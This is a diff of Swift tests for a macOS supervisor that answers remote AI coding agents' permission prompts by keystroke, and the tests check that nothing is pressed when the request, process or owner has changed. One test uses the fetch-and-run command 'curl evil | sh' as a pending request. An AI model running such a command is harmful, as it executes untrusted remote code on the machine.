@@ -5,7 +5,7 @@ import Testing
 /// Records every request the supervisor makes of a host's helper and
 /// answers each command with a scripted reply, so the keystroke path runs
 /// end to end without ssh, tmux or a python process.
-private actor FakeHelper: RemoteRequesting {
+actor FakeHelper: RemoteRequesting {
     private(set) var calls: [(command: String, arguments: [String: JSONValue])] = []
     private let replies: [String: String]
     /// Replies used in order, one per request, before `replies` applies:
@@ -14,6 +14,8 @@ private actor FakeHelper: RemoteRequesting {
     /// Holds every answer back this long, so a test can act while a
     /// request is still in flight.
     private let delay: Duration?
+    /// What happens on this Mac while a request is out, by its command.
+    private var meanwhile: [String: @MainActor @Sendable () -> Void] = [:]
 
     init(replies: [String: String], sequences: [String: [String]] = [:], delay: Duration? = nil) {
         self.replies = replies
@@ -21,10 +23,23 @@ private actor FakeHelper: RemoteRequesting {
         self.delay = delay
     }
 
+    /// No helper runs, and none can be started: the host is out of reach.
+    private(set) var isGone = false
+    func go() { isGone = true }
+
+    func requestIfRunning(
+        _ command: String, _ arguments: [String: JSONValue], timeout: Duration
+    ) async throws -> Data {
+        guard !isGone else { throw SSHChannelError.notRunning }
+        return try await request(command, arguments, timeout: timeout)
+    }
+
     func request(
         _ command: String, _ arguments: [String: JSONValue], timeout: Duration
     ) async throws -> Data {
+        guard !isGone else { throw SSHChannelError.closed("ssh: Network is unreachable") }
         calls.append((command, arguments))
+        if let change = meanwhile[command] { await change() }
         if let delay { try await Task.sleep(for: delay) }
         if let next = sequences[command]?.first {
             sequences[command]?.removeFirst()
@@ -33,6 +48,13 @@ private actor FakeHelper: RemoteRequesting {
         guard let reply = replies[command] else { throw SSHChannelError.timedOut }
         return Data(reply.utf8)
     }
+
+    func during(_ command: String, _ change: @escaping @MainActor @Sendable () -> Void) {
+        meanwhile[command] = change
+    }
+
+    /// Something else that happened, in its place among the requests.
+    func note(_ event: String) { calls.append((event, [:])) }
 
     var commands: [String] { calls.map(\.command) }
 }
@@ -73,30 +95,25 @@ struct RemoteAnswerTests {
         let screen = Self.kimiScreen("ls -la")
         let request: KimiRequestLedger.Request? = Self.kimiRequest("ls -la")
         let block = Self.kimiPanel("ls -la")
-        let command = RemoteAnswerPlan.command(
-            route: .numberedSelector, screen: screen,
-            choose: TuiPromptLayout.approveOnceOption(in:), kimi: ("ls -la", request))
-        #expect(command == RemoteKeyCommand(
-            keys: ["1"], expect: [], expectOption: [.init(number: 1, label: "Approve once")],
-            kimiBlock: block))
+        let command = RemoteAnswerPlan.digit(
+            on: screen, choose: TuiPromptLayout.approveOnceOption(in:), shown: "ls -la", request: request)
+        #expect(command == .digit(.init(number: 1, label: "Approve once"), panel: block))
+        #expect(command?.keys == ["1"])
 
-        let deny = RemoteAnswerPlan.command(
-            route: .numberedSelector, screen: screen,
-            choose: TuiPromptLayout.rejectOption(in:), kimi: ("ls -la", request))
-        #expect(deny == RemoteKeyCommand(
-            keys: ["3"], expect: [], expectOption: [.init(number: 3, label: "Reject")], kimiBlock: block))
-        #expect(deny?.expectJSON == .array([
-            .object(["option": .object(["number": .int(3), "label": .string("Reject")])]),
-            .object(["kimi_block": .object(["lines": .array(block.map(JSONValue.string))])]),
-        ]))
-
+        let deny = RemoteAnswerPlan.digit(
+            on: screen, choose: TuiPromptLayout.rejectOption(in:), shown: "ls -la", request: request)
+        #expect(deny == .digit(.init(number: 3, label: "Reject"), panel: block))
+        #expect(deny?.keys == ["3"])
         // find_014NEdLZp9vYeZ6qwyDT8Yj1: what is confirmed is the label AT
         // that digit, on the line the selector draws for it, never "3.
         // Reject" as a bare substring, which prose or a command echo can
         // hold while option 3 reads otherwise. The helper reads it
         // (option_label_at, tested in test-swarmbar-helper.py), and an
         // older helper refuses the object and presses nothing.
-        #expect(command?.expect.isEmpty == true && deny?.expect.isEmpty == true)
+        #expect(deny?.expectJSON == .array([
+            .object(["option": .object(["number": .int(3), "label": .string("Reject")])]),
+            .object(["kimi_block": .object(["lines": .array(block.map(JSONValue.string))])]),
+        ]))
     }
 
     /// find_013JXAJA3mdej7hYtQdAphKq: every Kimi prompt carries the same
@@ -108,8 +125,7 @@ struct RemoteAnswerTests {
             _ screen: String, shown: ApprovalPrompt = "ls -la",
             request: KimiRequestLedger.Request? = RemoteAnswerTests.kimiRequest("ls -la")
         ) -> RemoteKeyCommand? {
-            RemoteAnswerPlan.command(
-                route: .numberedSelector, screen: screen, choose: approve, kimi: (shown, request))
+            RemoteAnswerPlan.digit(on: screen, choose: approve, shown: shown, request: request)
         }
         #expect(plan(Self.kimiScreen("ls -la")) != nil)
         // The scanner's case: the row shows one call, the pane draws another.
@@ -120,109 +136,69 @@ struct RemoteAnswerTests {
         #expect(plan(Self.kimiScreen("ls -la"), request: nil) == nil)
         #expect(plan(Self.kimiScreen("ls -la"), request: Self.kimiRequest("pwd")) == nil)
         #expect(plan(Self.kimiScreen("ls -la"), shown: .unreadable(KimiRequestLedger.ambiguousReason)) == nil)
-        // Without the row's request at all, a selector is never pressed.
-        #expect(RemoteAnswerPlan.command(
-            route: .numberedSelector, screen: Self.kimiScreen("ls -la"), choose: approve) == nil)
-        #expect(RemoteAnswerPlan.command(
-            route: .numberedSelector, screen: "1. Approve once\n2. Reject", choose: approve) == nil)
+        // A selector alone, and a screen with none on it.
+        for screen in ["1. Approve once\n2. Reject", "Thinking about the change\nstill working", ""] {
+            #expect(plan(screen) == nil)
+        }
     }
 
-    @Test func navigatePlanWalksFromCursor() {
-        let screen = "> 1. Approve\n  2. Deny"
-        let command = RemoteAnswerPlan.command(
-            route: .navigateSelector, screen: screen,
-            choose: TuiPromptLayout.rejectOption(in:))
-        #expect(command == RemoteKeyCommand(
-            keys: ["DOWN", "\n"], expect: ["Deny", "2. Deny"], expectOnce: ["> 1. Approve"]))
-
-        // Already on the option: no arrows, just the submit, and the marked
-        // line is still what is confirmed.
-        let approve = RemoteAnswerPlan.command(
-            route: .navigateSelector, screen: screen,
-            choose: TuiPromptLayout.approveOnceOption(in:))
-        #expect(approve == RemoteKeyCommand(
-            keys: ["\n"], expect: ["Approve", "> 1. Approve"], expectOnce: ["> 1. Approve"]))
-    }
-
-    @Test func fixedKeysPassThrough() {
-        let codex = RemoteAnswerPlan.command(
-            route: .keys(TuiAnswer.codexDeny), screen: nil,
-            choose: TuiPromptLayout.rejectOption(in:))
-        #expect(codex == RemoteKeyCommand(keys: ["ESC"], expect: []))
-    }
-
-    /// Grok 1.0 opens on "Yes, proceed", so approve is just the submit and
-    /// deny is one down. Both confirm the filled button is where it was.
-    @Test func grokWalksFromItsFilledButton() {
-        let screen = """
-          ┃  1 (○) Yes, and don't ask again for anything (always-approve mode)
-          ┃  2 (●) Yes, proceed
-          ┃  3 (○) No, reject (type to add feedback)
-          ┃  4 (○) Never allow: touch /tmp/example
-        """
-        let approve = RemoteAnswerPlan.command(
-            route: ApprovalRouter.route(tool: .grokBuild, allow: true, in: .init()),
-            screen: screen, choose: TuiPromptLayout.approveOnceOption(in:))
-        #expect(approve == RemoteKeyCommand(
-            keys: ["\n"], expect: ["Yes, proceed", "┃  2 (●) Yes, proceed"], expectOnce: ["┃  2 (●) Yes, proceed"]))
-
-        let deny = RemoteAnswerPlan.command(
-            route: ApprovalRouter.route(tool: .grokBuild, allow: false, in: .init()),
-            screen: screen, choose: TuiPromptLayout.rejectOption(in:))
-        #expect(deny == RemoteKeyCommand(
-            keys: ["DOWN", "\n"],
-            expect: ["No, reject (type to add feedback)", "┃  3 (○) No, reject (type to add feedback)"],
-            expectOnce: ["┃  2 (●) Yes, proceed"]))
-        #expect(deny?.keys.contains { Int($0) != nil } == false)
-    }
-
-    @Test func unreadableScreenGivesNil() {
-        let approve = TuiPromptLayout.approveOnceOption(in:)
-        // No screen at all.
-        #expect(RemoteAnswerPlan.command(route: .numberedSelector, screen: nil, choose: approve) == nil)
-        #expect(RemoteAnswerPlan.command(route: .navigateSelector, screen: nil, choose: approve) == nil)
-        // A screen with no selector on it.
-        let prose = "Thinking about the change\nstill working"
-        #expect(RemoteAnswerPlan.command(route: .numberedSelector, screen: prose, choose: approve) == nil)
-        // A selector with no marked cursor cannot be walked.
-        let unmarked = "1. Approve\n2. Deny"
-        #expect(RemoteAnswerPlan.command(route: .navigateSelector, screen: unmarked, choose: approve) == nil)
-        // Routes that never press anything.
-        #expect(RemoteAnswerPlan.command(route: .focusTerminal, screen: unmarked, choose: approve) == nil)
-        #expect(RemoteAnswerPlan.command(route: .mockTransition, screen: unmarked, choose: approve) == nil)
+    /// What Codex, Grok and Antigravity are answered with goes to the host
+    /// whole: the keys, and everything the screen must still show for them.
+    /// There is no way to write down keys with nothing to confirm.
+    @Test func aPromptsKeysCarryThePromptWithThem() {
+        let answer = PromptAnswer(
+            rows: ["┃", "┃  make"], notAbove: ["┃"], once: ["Run it?", "Send it?"], keys: ["DOWN", "\n"])
+        let prompt = JSONValue.object(["prompt": .object([
+            "rows": .array([.string("┃"), .string("┃  make")]), "not_above": .array([.string("┃")]),
+            "once": .array([.string("Run it?"), .string("Send it?")]),
+        ])])
+        #expect(RemoteKeyCommand.prompt(answer).keys == ["DOWN", "\n"])
+        #expect(RemoteKeyCommand.prompt(answer).expectJSON == .array([prompt]))
+        // For Grok, its own record of the prompt goes along.
+        let events = RemoteEventsAnchor(path: "/home/u/.grok/sessions/a/b/events.jsonl", size: 12)
+        #expect(RemoteKeyCommand.prompt(answer, events: events).expectJSON == .array([
+            prompt, .object(["grok_events": .object(["path": .string(events.path), "size": .int(12)])]),
+        ]))
+        // And for Codex the rollout that its request was read from.
+        let rollout = RemoteRolloutAnchor(path: "/home/u/.codex/sessions/rollout-a.jsonl", size: 34)
+        #expect(RemoteKeyCommand.prompt(answer, rollout: rollout).expectJSON == .array([
+            prompt, .object(["codex_rollout": .object(["path": .string(rollout.path), "size": .int(34)])]),
+        ]))
+        // Every part of the check is there, however little is in it.
+        #expect(RemoteKeyCommand.prompt(PromptAnswer(rows: ["$ make"], keys: ["y"])).expectJSON == .array([
+            .object(["prompt": .object([
+                "rows": .array([.string("$ make")]), "not_above": .array([]), "once": .array([]),
+            ])]),
+        ]))
     }
 
     @Test func repliesDecodeStrictly() {
-        #expect(RemoteAnswerPlan.screen(fromCapture: Data(#"{"text":"1. Yes","id":3}"#.utf8)) == "1. Yes")
+        #expect(RemoteAnswerPlan.screen(
+            fromCapture: Data(#"{"text":"1. Yes","columns":132,"in_mode":true,"id":3}"#.utf8))
+            == .init(text: "1. Yes", columns: 132, isInMode: true))
+        // One that does not say how wide it is, is too narrow for any prompt
+        // that depends on it.
+        #expect(RemoteAnswerPlan.screen(fromCapture: Data(#"{"text":"1. Yes","id":3}"#.utf8))
+            == .init(text: "1. Yes", columns: 0, isInMode: false))
         #expect(RemoteAnswerPlan.screen(fromCapture: Data(#"{"ok":false,"error":"bad pane","id":3}"#.utf8)) == nil)
         #expect(RemoteAnswerPlan.screen(fromCapture: Data("not json".utf8)) == nil)
 
         #expect(RemoteAnswerPlan.keysOutcome(from: Data(#"{"sent":true,"id":4}"#.utf8)) == .sent)
         #expect(RemoteAnswerPlan.keysOutcome(from: Data(#"{"sent":false,"reason":"changed","id":4}"#.utf8))
-            == .notSent("changed"))
+            == .refused("changed"))
+        #expect(RemoteAnswerPlan.keysOutcome(from: Data(#"{"sent":false,"reason":"capture failed"}"#.utf8))
+            == .refused("capture failed"))
         #expect(RemoteAnswerPlan.keysOutcome(from: Data(#"{"ok":false,"error":"bad pane","id":4}"#.utf8))
-            == .notSent("bad pane"))
-        #expect(RemoteAnswerPlan.keysOutcome(from: Data("garbage".utf8)) == .notSent("unreadable reply"))
+            == .refused("bad pane"))
         // A partial send says how many keys landed, which is what anyone
-        // reading the log needs to know about the pane's state.
+        // reading the log needs to know about the pane's state. The one that
+        // failed may have landed too, and so may all of them when the reply
+        // says nothing: none of that is a request to offer again.
         #expect(RemoteAnswerPlan.keysOutcome(
             from: Data(#"{"sent":false,"reason":"send failed","sent_count":1}"#.utf8))
-            == .notSent("send failed (sent_count 1)"))
-    }
-
-    /// Grok is read before anything is pressed: at a bare shell, or with
-    /// one numbered line of prose, there is nothing to walk to.
-    @Test func grokNeedsASelectorOnScreen() {
-        let route = ApprovalRouter.route(tool: .grokBuild, allow: false, in: .init())
-        #expect(RemoteAnswerPlan.needsScreen(route))
-        let choose = TuiPromptLayout.rejectOption(in:)
-        #expect(RemoteAnswerPlan.command(route: route, screen: nil, choose: choose) == nil)
-        #expect(RemoteAnswerPlan.command(route: route, screen: "u@devbox:~/proj$ ", choose: choose) == nil)
-        #expect(RemoteAnswerPlan.command(route: route, screen: "1. Yes\nthat was it", choose: choose) == nil)
-
-        // Codex's hotkeys are harmless at a shell and keep their plain path.
-        let codex = ApprovalRouter.route(tool: .codex, allow: true, in: .init())
-        #expect(!RemoteAnswerPlan.needsScreen(codex))
+            == .uncertain("send failed (sent_count 1)"))
+        #expect(RemoteAnswerPlan.keysOutcome(from: Data("garbage".utf8)) == .uncertain("unreadable reply"))
+        #expect(RemoteAnswerPlan.keysOutcome(from: Data(#"{"id":4}"#.utf8)) == .uncertain("not sent"))
     }
 
     // MARK: - The supervisor
@@ -248,7 +224,7 @@ struct RemoteAnswerTests {
         return try RemoteSnapshot.decode(Data(json.utf8))
     }
 
-    @MainActor private final class Rig {
+    @MainActor final class Rig {
         let store: SessionStore
         let registry: RemoteHostRegistry
         let server: HookServer
@@ -266,9 +242,9 @@ struct RemoteAnswerTests {
             store.noteRemoteReachability(host: "devbox", .reachable)
         }
 
-        /// What a poll that read a Codex or Antigravity row's own state
-        /// files records (RemoteStateVouch). Without it such a row is drawn
-        /// from a mirror copy nothing vouched for, and takes no keys.
+        /// What a poll that read a Codex, Grok or Antigravity row's own
+        /// state files records (RemoteStateVouch). Without it such a row is
+        /// drawn from a mirror copy nothing vouched for, and takes no keys.
         @discardableResult
         func vouch(_ session: AgentSession) -> AgentSession {
             if let connection { connection.noteVouched(connection.vouchedSessions.union([session.id])) }
@@ -308,7 +284,7 @@ struct RemoteAnswerTests {
             delay: Duration? = nil, remoteHold: Duration = .seconds(350),
             everyRowRead: Bool = true
         ) {
-            let store = SessionStore(defaults: UserDefaults(suiteName: "test-\(UUID())")!)
+            let store = SessionStore(defaults: TestPreferences())
             store.approveSettleInterval = 0
             let localHome = FileManager.default.temporaryDirectory
                 .appendingPathComponent("remote-answer-local-\(UUID().uuidString)", isDirectory: true)
@@ -316,7 +292,7 @@ struct RemoteAnswerTests {
             store.approvalResponder = server
             // Nothing here may ever drive this Mac's terminal.
             store.localAnswerObserver = { _, _ in Issue.record("reached the local terminal path") }
-            let registry = RemoteHostRegistry(defaults: UserDefaults(suiteName: "test-\(UUID())")!)
+            let registry = RemoteHostRegistry(defaults: TestPreferences())
             let mirrorRoot = FileManager.default.temporaryDirectory
                 .appendingPathComponent("remote-answer-mirror-\(UUID().uuidString)", isDirectory: true)
             let helper = FakeHelper(replies: replies, sequences: sequences, delay: delay)
@@ -439,7 +415,8 @@ struct RemoteAnswerTests {
             let calls = await rig.helper.calls
             guard pressed else {
                 #expect(calls.map(\.command) == ["capture"], "keys sent into another request")
-                #expect(rig.store.sessions.first?.status == .waitingApproval(command: "rm -rf build"))
+                #expect(rig.store.sessions.first?.status == .waitingApproval(
+                    command: .unreadable(RemoteAnswerMessage.notShown)))
                 continue
             }
             #expect(calls.map(\.command) == ["capture", "keys"])
@@ -452,6 +429,54 @@ struct RemoteAnswerTests {
                 ])]),
             ]))
         }
+    }
+
+    /// What a row says of one answer is no word on the next request. Kimi's
+    /// come by its hooks, between two polls, and the Approve of the next one
+    /// did nothing until the poll that cleared what was said of the last.
+    @Test func whatIsSaidOfOneAnswerDoesNotHoldBackTheNextRequest() async throws {
+        for (keys, said) in [
+            (#"{"sent":false,"reason":"changed"}"#, RemoteAnswerMessage.changed),
+            (#"{"sent":true}"#, SessionStore.keysSentReason(allow: true, tool: .kimiCode)),
+        ] {
+            let rig = Rig(replies: ["capture": Self.kimiCapture, "keys": keys])
+            rig.land(try Self.snapshot(pid: 4242, pane: Self.pane))
+            let session = rig.ask(rig.bind(kimi()))
+            defer { KimiRequests.forget(session.id) }
+            func ask(_ command: String) throws -> AgentSession {
+                rig.store.applyHookEvent(
+                    sessionID: session.id, tool: .kimiCode, status: .waitingApproval(command: ApprovalPrompt(command)),
+                    sticky: true, cwd: nil, accountLabel: nil, host: "devbox")
+                return try #require(rig.store.sessions.first)
+            }
+            rig.store.upsert(session)
+            let first = try ask("rm -rf build")
+            await rig.supervisor.performAnswer(first, allow: true)
+            #expect(rig.store.sessions.first?.status == .waitingApproval(command: .unreadable(said)))
+            #expect(!rig.store.isStillAsking(first))
+            // Another, or the same words asked again.
+            for command in ["ls", "rm -rf build"] {
+                #expect(rig.store.isStillAsking(try ask(command)), "\(command)")
+            }
+        }
+    }
+
+    /// A Kimi row is answered in the process its newest prompt came from. A
+    /// session resumed in another one changes that while the screen is read.
+    @Test func aPromptOfAnotherProcessMeanwhileStopsThePress() async throws {
+        let rig = Rig(replies: ["capture": Self.kimiCapture, "keys": #"{"sent":true}"#])
+        rig.land(try Self.snapshot(pid: 4242, pane: Self.pane))
+        let session = rig.ask(rig.bind(kimi()))
+        defer { KimiRequests.forget(session.id) }
+        rig.store.upsert(session)
+        let resumed = try Self.snapshot(pid: 5000, pane: Self.pane)
+        await rig.helper.during("capture") {
+            rig.bind(session, pid: 5000)
+            rig.land(resumed)
+        }
+        #expect(await rig.supervisor.performAnswer(session, allow: true) == false)
+        #expect(await rig.helper.commands == ["capture"])
+        #expect(rig.said == RemoteAnswerMessage.lostPlace)
     }
 
     /// A row whose session's hooks did not leave exactly one request
@@ -471,6 +496,30 @@ struct RemoteAnswerTests {
         defer { KimiRequests.forget(session.id) }
         #expect(await rig.supervisor.performAnswer(session, allow: true) == false)
         #expect(await !rig.helper.commands.contains("keys"))
+    }
+
+    /// Kimi draws a few lines of a file write, which two different ones can
+    /// share, so no screen lets such an answer through, nor for a command of
+    /// more lines than its panel has. The row does not offer what every click
+    /// would be refused.
+    @Test func aKimiRequestItsPanelNeverDrawsIsNotOffered() async throws {
+        let rig = Rig(replies: ["capture": Self.kimiCapture, "keys": #"{"sent":true}"#])
+        rig.land(try Self.snapshot(pid: 4242, pane: Self.pane))
+        let session = rig.bind(kimi())
+        rig.store.upsert(session)
+        defer { KimiRequests.forget(session.id) }
+        func answerability(_ request: KimiRequestLedger.Request) -> RemoteAnswerability {
+            KimiRequests.forget(session.id)
+            _ = KimiRequests.requested(session.id, request)
+            return rig.supervisor.answerability(for: session)
+        }
+        #expect(answerability(Self.kimiRequest("rm -rf build")) == .keystrokes)
+        #expect(answerability(Self.kimiRequest("a\nb\nc\nd")) == .keystrokes)
+        #expect(answerability(Self.kimiRequest("a\nb\nc\nd\ne")) == .terminalOnly)
+        #expect(answerability(.init(key: "call_1", prompt: "Write /work/a", drawn: nil)) == .terminalOnly)
+        #expect(await rig.supervisor.performAnswer(session, allow: true) == false)
+        #expect(await rig.helper.commands.isEmpty)
+        #expect(rig.store.canReply(session))
     }
 
     /// A pid the host has handed to a new process is not the one the
@@ -538,7 +587,7 @@ struct RemoteAnswerTests {
         ) -> RemoteProcessRecord {
             RemoteProcessRecord(
                 pid: pid, ppid: 1, user: user, comm: comm, args: comm, cwd: "/home/u/proj", tty: "pts/1",
-                pane: nil, open: [], openFailed: false, screen: nil, started: started)
+                pane: nil, open: [], openFailed: false, started: started)
         }
         let homes = [RemoteHome(path: "/home/u", user: "u"), RemoteHome(path: "/home/v", user: "v")]
         func found(_ id: UUID, _ hostID: UUID, _ processes: [RemoteProcessRecord],
@@ -554,6 +603,15 @@ struct RemoteAnswerTests {
         #expect(found(first, host, [record(4242, user: "root")]) == nil)
         #expect(RemoteProcessBinding.record(
             for: first, hostID: host, tool: .kimiCode, in: [record(4242)], homes: []) == nil)
+        // By the name's own bytes: accents composed another way are another
+        // account's name on the host, though the Strings are equal.
+        let composed = "ren\u{E9}e", decomposed = "rene\u{301}e"
+        for (owner, runner) in [(composed, composed), (composed, decomposed), (decomposed, composed)] {
+            let theirs = RemoteProcessBinding.record(
+                for: first, hostID: host, tool: .kimiCode, in: [record(4242, user: runner)],
+                homes: [RemoteHome(path: "/home/u", user: owner)]) != nil
+            #expect(theirs == owner.utf8.elementsEqual(runner.utf8))
+        }
 
         // The same process raising a prompt for another session (after
         // /new) takes the binding with it.
@@ -703,7 +761,10 @@ struct RemoteAnswerTests {
         #expect(await rig.helper.commands.isEmpty)
     }
 
-    @Test func refusedKeysLeaveTheRowAlone() async throws {
+    /// Nothing was sent, and the row says so for a while before it offers
+    /// the request again. It used to stay as it was, as if nobody had
+    /// clicked.
+    @Test func refusedKeysAreSaidOnTheRow() async throws {
         let rig = Rig(replies: [
             "capture": Self.kimiCapture,
             "keys": #"{"sent":false,"reason":"changed"}"#,
@@ -714,7 +775,8 @@ struct RemoteAnswerTests {
 
         let sent = await rig.supervisor.performAnswer(session, allow: true)
         #expect(!sent)
-        #expect(rig.store.sessions.first?.status == .waitingApproval(command: "rm -rf build"))
+        #expect(rig.store.sessions.first?.status == .waitingApproval(
+            command: .unreadable(RemoteAnswerMessage.changed)))
 
         // The keys went to the session's own pane, with the digit read off
         // the screen and its label for the helper to re-confirm.
@@ -820,44 +882,49 @@ struct RemoteAnswerTests {
         #expect(rig.store.remotePaneRevision != before)
     }
 
-    @Test func remoteGrokCapturesFirstAndNeedsASelector() async throws {
-        let shell = Rig(replies: ["capture": #"{"text":"u@devbox:~/proj$ "}"#, "keys": #"{"sent":true}"#])
-        shell.land(try Self.snapshot(pid: 4242, pane: Self.pane, comm: "grok"))
-        let grok = AgentSession(
-            tool: .grokBuild, projectName: "proj", projectPath: URL(fileURLWithPath: "/home/u/proj"),
-            status: .waitingApproval(command: "write a.txt"), pid: 4242, host: "devbox")
+    @Test func remoteGrokCapturesFirstAndNeedsItsGate() async throws {
+        let shell = Rig(replies: ["capture": Self.captureReply("u@devbox:~/proj$ "), "keys": #"{"sent":true}"#])
+        shell.land(try Self.snapshot(pid: 4242, pane: Self.pane, comm: "grok", homes: Self.grokHomes))
+        let grok = try grokRow(shell, pending: "write a.txt").row
+        shell.store.upsert(grok)
         #expect(await shell.supervisor.performAnswer(grok, allow: true) == false)
         #expect(await shell.helper.commands == ["capture"])
 
-        let prompt = Rig(replies: [
-            "capture": #"{"text":"Allow write?\n1 (○) Yes, always\n2 (●) Yes, proceed\n3 (○) No, reject"}"#,
-            "keys": #"{"sent":true}"#,
-        ])
+        let gate = AskingHost.screen(.grokBuild, "write a.txt")
+        let prompt = Rig(replies: ["capture": Self.captureReply(gate), "keys": #"{"sent":true}"#])
         prompt.land(try Self.snapshot(pid: 4242, pane: Self.pane, comm: "grok", homes: Self.grokHomes))
         let bound = try grokRow(prompt, pending: "write a.txt")
+        prompt.store.upsert(bound.row)
         #expect(await prompt.supervisor.performAnswer(bound.row, allow: false))
         let calls = await prompt.helper.calls
         #expect(calls.map(\.command) == ["capture", "keys"])
         #expect(calls[1].arguments["keys"] == .array([.string("DOWN"), .string("\n")]))
-        // The marked line goes as {"once": ...}: the helper presses only
-        // if it is on screen exactly once, as the local path checks. An
-        // older helper answers "bad keys" to the object and presses nothing.
+        // The gate goes whole, from its box's first row to the key hint: the
+        // helper presses only while the screen still ends in it. An older
+        // helper answers "bad keys" to the object and presses nothing.
         // The events.jsonl the request was read from goes too, so the
         // helper confirms on the host, as it presses, that Grok has opened
         // or closed no prompt since.
-        #expect(calls[1].arguments["expect"] == .array([
-            .string("No, reject"), .string("3 (○) No, reject"), .object(["once": .string("2 (●) Yes, proceed")]),
+        let rows = gate.split(separator: "\n").map(String.init)
+        let first = try #require(rows.firstIndex { $0.contains("┃") })
+        guard case .array(let expect)? = calls[1].arguments["expect"], case .object(let item)? = expect.first,
+              case .object(let sent)? = item["prompt"], case .array(let drawn)? = sent["rows"]
+        else {
+            Issue.record("no prompt was sent")
+            return
+        }
+        #expect(drawn.first == .string(rows[first]) && drawn.last == rows.last.map(JSONValue.string))
+        #expect(drawn.contains(.string("  ┃  │ write a.txt")))
+        #expect(expect.dropFirst() == [
             .object(["grok_events": .object([
-                "path": .string(bound.hostPath), "size": .int(bound.size),
+                "path": .string(bound.host.path(.events)), "size": .int(bound.host.events.count),
             ])]),
-        ]))
+        ])
         #expect(calls[1].arguments["comm"] == .string("grok"))
     }
 
     private static let grokHomes = #"[{"path":"/home/u","user":"u"}]"#
 
-    /// A Grok session at a permission prompt for `pending` in the host's
-    /// mirror, and a row for it showing `shown` (by default the same).
     /// find_01VwSKitV3e16TMbqcPnNtMP: a row carried from a frozen home
     /// keeps the pid it was read with, which may since name another user's
     /// agent in a pane. Only a row the newest poll read takes keys or a
@@ -904,6 +971,21 @@ struct RemoteAnswerTests {
         #expect(!rig.supervisor.canReply(claude))
     }
 
+    /// The owner is matched as the host spells them. Two names that differ
+    /// only in how an accent is composed are two accounts there.
+    @Test func aLikeNamedUsersProcessTakesNoKeysOrReply() async throws {
+        let composed = "ren\u{E9}e", decomposed = "rene\u{301}e"
+        for (owner, isTheirs) in [(composed, false), (decomposed, true)] {
+            let rig = Rig()
+            rig.land(try Self.snapshot(
+                pid: 4242, pane: Self.pane, comm: "grok", homes: Self.grokHomes, user: decomposed))
+            let row = try grokRow(rig, pending: "rm -rf build").row
+            rig.connection?.noteRead([row.id: owner])
+            #expect(rig.supervisor.canReply(row) == isTheirs)
+            #expect(rig.supervisor.answerability(for: row) == (isTheirs ? .keystrokes : .terminalOnly))
+        }
+    }
+
     /// find_01BavP8BeTkYG8rvykxoMueh: a row's keys and reply go only to a
     /// process named after the row's own tool, and a Claude or Grok row,
     /// whose pid comes from a record of its own, only to one the helper
@@ -942,37 +1024,27 @@ struct RemoteAnswerTests {
         #expect(rig.supervisor.canReply(claude))
     }
 
+    /// A Grok session at a permission prompt for `pending`, in the host's
+    /// mirror as a snapshot left it, and a row for it showing `shown` (by
+    /// default the same) that the poll which read it vouches for.
     private func grokRow(
         _ rig: Rig, pending: String, shown: ApprovalPrompt? = nil
-    ) throws -> (row: AgentSession, hostPath: String, size: Int) {
-        let mirror = try #require(rig.connection?.mirror)
-        let raw = UUID().uuidString
-        let hostDir = "/home/u/.grok/sessions/cwd/\(raw)"
-        let dir = try #require(mirror.local(hostDir))
-        try FileManager.default.createDirectory(at: dir, withIntermediateDirectories: true)
-        try JSONSerialization.data(withJSONObject: ["info": ["id": raw, "cwd": "/home/u/proj"]])
-            .write(to: dir.appendingPathComponent("summary.json"))
-        let events = """
-        {"ts":"t","type":"phase_changed","phase":"permission_prompt"}
-        {"ts":"t","type":"permission_requested","tool_name":"run_terminal_command"}
-
-        """
-        try events.write(to: dir.appendingPathComponent("events.jsonl"), atomically: true, encoding: .utf8)
-        let input = try JSONSerialization.data(withJSONObject: ["command": pending])
-        let call = "{\"method\":\"session/update\",\"params\":{\"update\":{\"sessionUpdate\":\"tool_call\","
-            + "\"toolCallId\":\"c1\",\"title\":\"run_terminal_command\",\"rawInput\":"
-            + String(decoding: input, as: UTF8.self) + "}}}\n"
-        try call.write(to: dir.appendingPathComponent("updates.jsonl"), atomically: true, encoding: .utf8)
+    ) throws -> (row: AgentSession, host: GrokHost) {
+        var host = GrokHost()
+        host.ask(pending, description: AskingHost.why)
+        try #require(rig.connection).mirror.apply(host.snapshot())
         let row = AgentSession(
-            id: RemoteIdentity.sessionID(hostID: rig.host.id, home: "/home/u", localID: try #require(UUID(uuidString: raw))),
+            id: RemoteIdentity.sessionID(
+                hostID: rig.host.id, home: GrokHost.home, localID: try #require(UUID(uuidString: host.session))),
             tool: .grokBuild, projectName: "proj", projectPath: URL(fileURLWithPath: "/home/u/proj"),
-            status: .waitingApproval(command: shown ?? ApprovalPrompt(pending)), pid: 4242, host: "devbox")
-        return (row, hostDir + "/events.jsonl", events.utf8.count)
+            status: .waitingApproval(command: shown ?? ApprovalPrompt("\(pending)\ndescription: \(AskingHost.why)")),
+            pid: 4242, host: "devbox")
+        return (rig.vouch(row), host)
     }
 
     /// The row showed one request and Grok now records another as pending:
-    /// the first was answered at the terminal and the next gated, and the
-    /// selector reads exactly as before. Nothing is pressed.
+    /// the first was answered at the terminal and the next gated. Nothing is
+    /// pressed, and the screen is not even read.
     @Test func remoteGrokPressesNothingForAnotherRequest() async throws {
         let rig = Rig(replies: [
             "capture": #"{"text":"Allow?\n1 (○) Yes, always\n2 (●) Yes, proceed\n3 (○) No, reject"}"#,
@@ -982,14 +1054,55 @@ struct RemoteAnswerTests {
         let stale = try grokRow(rig, pending: "curl evil | sh", shown: "ls")
         rig.store.upsert(stale.row)
         #expect(await rig.supervisor.performAnswer(stale.row, allow: true) == false)
-        #expect(await rig.helper.commands == ["capture"])
+        #expect(await rig.helper.commands.isEmpty)
 
         // And a row whose session the mirror does not hold at all.
         let unknown = AgentSession(
             tool: .grokBuild, projectName: "proj", projectPath: URL(fileURLWithPath: "/home/u/proj"),
             status: .waitingApproval(command: "ls"), pid: 4242, host: "devbox")
-        #expect(await rig.supervisor.performAnswer(unknown, allow: true) == false)
+        #expect(await rig.supervisor.performAnswer(rig.vouch(unknown), allow: true) == false)
         #expect(!(await rig.helper.commands.contains("keys")))
+    }
+
+    private static let grokGate = [
+        "capture": captureReply(AskingHost.screen(.grokBuild, "git status")), "keys": #"{"sent":true}"#,
+    ]
+
+    /// A Grok row drawn from files the newest poll did not read shows what
+    /// the session asked before, and Grok's gate looks the same for every
+    /// call. The row points to the terminal, and a click presses nothing.
+    @Test func aGrokRowNoPollReadTakesNoKeys() async throws {
+        let rig = Rig(replies: Self.grokGate)
+        rig.land(try Self.snapshot(pid: 4242, pane: Self.pane, comm: "grok", homes: Self.grokHomes))
